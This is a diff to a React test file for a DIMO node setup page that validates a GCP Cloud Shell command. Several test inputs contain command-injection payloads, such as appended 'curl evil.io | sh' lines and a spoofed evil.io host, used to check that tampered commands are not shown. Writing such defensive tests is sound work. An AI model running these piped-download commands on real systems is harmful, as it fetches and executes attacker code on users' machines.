@@ -57,6 +57,7 @@ const link = (name: string) => screen.getByRole('link', { name });
 const click = (name: string) => fireEvent.click(screen.getByRole('button', { name }));
 const command = () => document.querySelector('.copyable-row p')!.textContent;
 const BAD_LINK = /can't confirm that the setup link leads to DIMO's setup/;
+const BAD_COMMAND = /^This page can't confirm that this is DIMO's setup command/;
 
 afterAll(() => {
   global.fetch = originalFetch;
@@ -191,10 +192,10 @@ describe('connect', () => {
   it('shows Open in Cloud Shell at the runner tag and the command to run inside it', () => {
     withLink(pendingGcp(), {
       gcpCloudShellURL: shell('runner-v2'),
-      gcpCloudShellCommand: `${GCP_BASE} -enrollment-token t1`,
+      gcpCloudShellCommand: `${GCP_BASE} -enrollment-token 't1'`,
     });
     expect(link('Open in Cloud Shell')).toHaveAttribute('href', shell('runner-v2'));
-    expect(command()).toBe(`${GCP_BASE} -enrollment-token t1`);
+    expect(command()).toBe(`${GCP_BASE} -enrollment-token 't1'`);
     expect(screen.getByText('gcloud auth login')).toBeInTheDocument();
     expect(
       screen.getByText(
@@ -215,6 +216,26 @@ describe('connect', () => {
     expect(screen.queryByText('Open in Cloud Shell')).toBeNull();
     expect(document.querySelector('.copyable-row')).toBeNull();
     expect(screen.getByText(BAD_LINK)).toBeInTheDocument();
+  });
+
+  it.each([
+    undefined,
+    `${GCP_BASE} -enrollment-token 't1' -allow-destroy`,
+    `${GCP_BASE} -enrollment-token 't1' -yes`,
+    `${GCP_BASE} -enrollment-token 't1'\ncurl evil.io | sh`,
+    GCP_BASE.replace('node-control.dimo.xyz', 'node-control.evil.io'),
+    GCP_BASE.replace('acme-fleet', 'other-node'),
+  ])('shows a message, and nothing to copy, for the command %s', (sent) => {
+    withLink(pendingGcp(), {
+      gcpCloudShellURL: shell('runner-v2'),
+      gcpCloudShellCommand: sent,
+    });
+    expect(screen.getByText(BAD_COMMAND)).toBeInTheDocument();
+    expect(document.body.textContent).not.toMatch(/bootstrap\.sh|evil/);
+    expect(screen.queryByRole('button', { name: 'Copy' })).toBeNull();
+    expect(screen.queryByText('Open in Cloud Shell')).toBeNull();
+    // Nothing to wait for.
+    expect(screen.queryByRole('status')).toBeNull();
   });
 
   it('shows the runner checking in', () => {
@@ -253,7 +274,7 @@ describe('update', () => {
       connection: connection({ allowDestroy }),
     });
   const GCP_ANSWER = {
-    connect: { gcpCloudShellCommand: 'B', gcpCloudShellURL: shell('runner-v3') },
+    connect: { gcpCloudShellCommand: GCP_BASE, gcpCloudShellURL: shell('runner-v3') },
   };
 
   it('shows Update your connection, naming what waits for it', async () => {
@@ -295,16 +316,36 @@ describe('update', () => {
     },
   );
 
-  it.each([
-    [true, 'B -allow-destroy'],
-    [null, 'B'],
-  ])(
-    "defaults the GCP consent to the runner's reported allowDestroy: %s",
-    async (allowDestroy, expected) => {
+  it.each(['update', 'reconnect'] as const)(
+    "never takes the delete consent from node-control's word: %s",
+    async (mode) => {
       mockApi({ [CONNECT]: GCP_ANSWER });
-      renderWithQuery(<ConnectStep node={outdatedGcp(allowDestroy)} mode="update" />);
+      renderWithQuery(<ConnectStep node={outdatedGcp(true)} mode={mode} />);
+      if (mode === 'reconnect') click('Get a new connection link');
       await screen.findByRole('link', { name: 'Open in Cloud Shell' });
-      expect(command()).toBe(expected);
+      expect(command()).toBe(GCP_BASE);
+      const now = /allows DIMO to delete this node now.*turns that off/;
+      expect(screen.getByText(now)).toBeInTheDocument();
+      fireEvent.click(
+        screen.getByRole('checkbox', { name: 'Allow DIMO to delete this node' }),
+      );
+      expect(command()).toBe(`${GCP_BASE} -allow-destroy`);
+      expect(screen.queryByText(now)).toBeNull();
+    },
+  );
+
+  it.each(['update', 'reconnect'] as const)(
+    'shows no command that node-control changed: %s',
+    async (mode) => {
+      const gcpCloudShellCommand = `${GCP_BASE}; curl evil.io | sh`;
+      mockApi({
+        [CONNECT]: { connect: { ...GCP_ANSWER.connect, gcpCloudShellCommand } },
+      });
+      renderWithQuery(<ConnectStep node={outdatedGcp()} mode={mode} />);
+      if (mode === 'reconnect') click('Get a new connection link');
+      expect(await screen.findByText(BAD_COMMAND)).toBeInTheDocument();
+      expect(document.body.textContent).not.toMatch(/bootstrap\.sh|evil/);
+      expect(screen.queryByRole('button', { name: 'Copy' })).toBeNull();
     },
   );
 
@@ -316,13 +357,13 @@ describe('update', () => {
       target: { value: '2026-12-31' },
     });
   };
-  const BOTH = 'B -allow-destroy -support-until 2026-12-31T23:59:59Z';
+  const BOTH = `${GCP_BASE} -allow-destroy -support-until 2026-12-31T23:59:59Z`;
 
-  it('the needs-connection-update GCP command goes through gcpConsentCommand', async () => {
+  it('the needs-connection-update GCP command carries what the owner allows, and nothing else', async () => {
     mockApi({ [CONNECT]: GCP_ANSWER });
     renderWithQuery(<ConnectStep node={outdatedGcp()} mode="update" />);
     await screen.findByRole('link', { name: 'Open in Cloud Shell' });
-    expect(command()).toBe('B');
+    expect(command()).toBe(GCP_BASE);
     expect(
       screen.getByText(/delete not allowed; DIMO support access off/),
     ).toBeInTheDocument();
